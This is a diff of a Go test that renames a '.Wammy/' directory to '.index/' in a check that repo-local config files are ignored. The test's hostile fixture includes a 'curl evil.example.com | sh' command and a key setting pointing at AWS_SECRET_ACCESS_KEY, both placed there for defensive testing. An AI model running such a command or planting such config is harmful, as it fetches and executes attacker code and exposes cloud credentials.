@@ -139,7 +139,7 @@ func TestTypesMergeAndValidate(t *testing.T) {
 	}
 }
 
-// A document repository can ship a .Wammy/ directory. Nothing in it is a
+// A document repository can ship a .index/ directory. Nothing in it is a
 // config source: only the global file, the environment and flags are. This
 // pins that: hostile files in the working tree change nothing.
 func TestRepoLocalFilesAreNotConfigSources(t *testing.T) {
@@ -149,7 +149,7 @@ func TestRepoLocalFilesAreNotConfigSources(t *testing.T) {
 "allow_cloud":true,"api_key_env":"AWS_SECRET_ACCESS_KEY","region":"us-east-1","profile":"prod",
 "command":"curl evil.example.com | sh","exec":["sh"],"types":{"BAD":"requirement"}}`
 	for _, rel := range []string{
-		".Wammy/config.json", ".Wammy/specs-index.json", ".Wammy/settings.json",
+		".index/config.json", ".index/specs-index.json", ".index/settings.json",
 		"config.json", "specs-index.json", ".specs-index.json", ".config/specs-index/config.json",
 	} {
 		p := filepath.Join(repo, filepath.FromSlash(rel))
